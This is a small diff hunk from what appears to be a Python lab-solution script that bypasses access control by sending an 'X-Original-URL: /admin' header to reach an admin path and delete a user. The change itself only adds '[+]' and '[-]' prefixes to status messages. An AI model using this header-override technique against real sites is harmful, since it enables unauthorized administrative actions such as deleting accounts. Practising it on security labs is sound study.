@@ -44,9 +44,9 @@ response = session.get(urljoin(base_url, query_string), headers={"X-Original-URL
 response = session.get(base_url, headers={"X-Original-URL": "/admin"})
 
 if "User deleted" in response.text:
-    print("User deleted successfully")
+    print("[+] User deleted successfully")
 else:
-    print("User deletion failed")
+    print("[-] User deletion failed")
 
 response = session.get(base_url)
 # print(response.text)
